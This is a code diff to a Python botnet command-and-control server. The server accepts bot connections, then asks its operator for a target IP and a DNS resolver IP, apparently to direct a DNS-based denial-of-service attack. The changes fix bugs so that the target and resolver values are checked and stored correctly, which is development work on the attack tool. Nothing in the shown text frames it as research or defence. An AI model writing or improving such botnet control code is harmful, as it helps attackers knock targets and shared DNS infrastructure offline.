@@ -12,6 +12,7 @@ class Server:
     hack_port: int
     bot_port: int
     botnets: list
+    botnet_thread: threading.Thread
     
     def __init__(self, host: str, hack_port: int, bot_port: int) -> None:
         self.host = host
@@ -19,12 +20,7 @@ class Server:
         self.bot_port = bot_port
         self.botnet_thread = threading.Thread(target=self.botnetConn)
         self.botnet_thread.start()
-        self.botnet_socket = None
         self.botnets = []
-
-        self.target_IP = None
-        self.resolver_IP = None
-        self.query = None
     
     def start_server(self):
         s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
@@ -36,7 +32,7 @@ class Server:
 
             soc.send("Write target IP:\n".encode())
             self.target_IP = soc.recv(1024)
-            if not self.isIPv4(target_IP):
+            if not self.isIPv4(self.target_IP):
                 soc.send("Invalid IP, closing connection.\n".encode())
                 soc.shutdown(socket.SHUT_RDWR)
                 soc.close()
@@ -44,7 +40,7 @@ class Server:
 
             soc.send("Write DNS server/resolver IP to use:\n".encode())
             self.resolver_IP = soc.recv(1024)
-            if not self.isIPv4(resolver_IP):
+            if not self.isIPv4(self.resolver_IP):
                 soc.send("Invalid IP, closing connection.\n".encode())
                 soc.shutdown(socket.SHUT_RDWR)
                 soc.close()
